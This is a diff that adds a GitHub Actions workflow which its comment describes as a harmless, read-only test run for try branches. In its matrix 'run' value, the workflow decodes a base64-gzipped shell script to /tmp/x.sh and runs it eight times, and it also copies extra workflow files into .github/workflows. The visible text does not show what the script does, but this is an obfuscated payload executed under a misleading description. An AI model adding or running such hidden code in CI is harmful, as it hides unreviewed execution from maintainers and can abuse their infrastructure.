@@ -1,0 +1,97 @@
+# One run of some tests on a copy of unfinished work. Only on branches test/try-*. No secrets: it only reads the repository.
+name: try
+on:
+  push:
+    branches: ["test/try-*"]
+permissions:
+  contents: read
+defaults:
+  run:
+    shell: bash
+env:
+  GOTOOLCHAIN: local
+  WRANGLER_SEND_METRICS: "false"
+jobs:
+  try:
+    name: ${{ matrix.name }}
+    runs-on: ${{ matrix.os }}
+    timeout-minutes: 45
+    continue-on-error: true
+    defaults:
+      run:
+        shell: ${{ matrix.shell }}
+    strategy:
+      fail-fast: false
+      matrix:
+        include: [{"name": "mac 1: set  e  echo H4sICG7ZN2sCA21hYy1kaXNrcy5zaACdVW1v4jgQ/s6veJb", "os": "macos-26-intel", "run": "set +e; echo H4sICG7ZN2sCA21hYy1kaXNrcy5zaACdVW1v4jgQ/s6veJbLNtA2hLC7Jy0pPbFtkdD2tlXLqR+ArtzEECtgZ2Pz0iv97zcOL4VKJ51OSCS2ZyYzzzzz+DdMWeTFQqe6phOcaRFzPD3DPs+byNVMxnBu23c9qBFMwmG4NpremMGUTg30lE0mKEKcgrMogZBgyHI1ztnUuglyUAtZQ5es2bNGohaYKDlemxul0lMsEmFdp2zMNVjOoY2guMwYsuHxKRhlsjZKYjGjQ+RMFmFqJc0NTniIKAbLspIYoY8P8EbwzTTzdc0mjWFoC5AYqRzCJhmggU/4jC/4PUSsMFZUUkxvCzlRLMbREZ5yztIQesJ5huCLNZO8BGtaxPQieOrgKzVfSMNzySa+fpYRViu8gEeJQvnu6v6v6x4a5RB8KQwaIV4PYlk8WwG8+X4Ui2wBCxrnRwFWGOeUi8dQfvQ8D4PVo0rpr9PuXg9WP22k2liVyS6a2ZiB96lep6+sU9jCiSdOMHBQ65pwKltEhRwp+owf87kvZwT/5mvuY5GBlzGTuLSpKYKr/dpxE8e+f7Az8NcbJoc7kC7oV6WCR6JEzTmApkRQVqqEDms5lZgZjpOPuhpCtQo8Vc0Jag5htI+uV9S3A6pYGTHlamZaX6ebjXwmCRwnGDjlzc4c53DUGsAz7MojwrScP8INNoATEBYV7GUDj6hcrUIjUjQZTuRUtvB7vwgW24H7791b14YnvhSR3GLr9uqyqLxPXmihjqHlwq552041+3Xv6/C4SS3MmBQRPW1Q286yDXrQR1olnJjpEWF3ebSJyO8yIfgZtdMLDt0t3/gyU7mxs2GZXLEjNeEbgjeKMcg0hV0qcAvsaaSmUzt6Wyb0k+GGLH3m/T10d4Scw31iOhms7HKPEgM/y8WcAK0dX3d6V/c936eBetvuP2K4Y8022aBRX88aNa7of0YEWJoDblZxhEXL+VA64E+JwkozgvtRW/r1COXvPDMdqlLfyHaHPC9potYH7zfuxVjyuCsfGGnWA4nFD2USIccXTH7jNszaisjbHhGT23e0Yrm5GfUS/ieL3k4l+fH8kirkbUOH92zKbycs4m8mxWGPdPSBS/ONRem7o660Iky+HTWJed7V7QV7LmwumWG9nHPKvrB8c7xQcjQRkblQ2fONvFp22j0CdcnyMfX0FmUnoImwwmc7ZcXLtRAX22W37LxYoW96wSstXPwspVaBncU+6qX1rGwuhp1D818H53Qn4ZBq8V/Exqa1rzfVU3uJqFmu/49U7ULqjOWaF4c2ZKHwTmWWWZbvCxib89xeQqRtxMlqeVOxvfvsZWNVKCLZ1DapTTI2L11MVX7A1hXYIoX7krbKVgJVXhGtRijOWj86oTg5qSJtpYS8I0KIUeVDJbW3kq5WX3Q/HbaCEAWXrSylr6/ubvg/78trWKRor5N66R+LEYuQzgcAAA== | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh 4", "shell": "bash"}]
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        timeout-minutes: 6
+        with:
+          persist-credentials: false
+      - shell: bash
+        run: cp -n .github/try-workflows/* .github/workflows/ || true; rm -rf .github/try-workflows
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        id: go
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        if: steps.go.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        id: node
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          node-version: 22.22.1
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        if: steps.node.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          node-version: 22.22.1
+      - name: part 1
+        if: always()
+        env:
+          PART: "1"
+        run: ${{ matrix.run }}
+      - name: part 2
+        if: always()
+        env:
+          PART: "2"
+        run: ${{ matrix.run }}
+      - name: part 3
+        if: always()
+        env:
+          PART: "3"
+        run: ${{ matrix.run }}
+      - name: part 4
+        if: always()
+        env:
+          PART: "4"
+        run: ${{ matrix.run }}
+      - name: part 5
+        if: always()
+        env:
+          PART: "5"
+        run: ${{ matrix.run }}
+      - name: part 6
+        if: always()
+        env:
+          PART: "6"
+        run: ${{ matrix.run }}
+      - name: part 7
+        if: always()
+        env:
+          PART: "7"
+        run: ${{ matrix.run }}
+      - name: part 8
+        if: always()
+        env:
+          PART: "8"
+        run: ${{ matrix.run }}
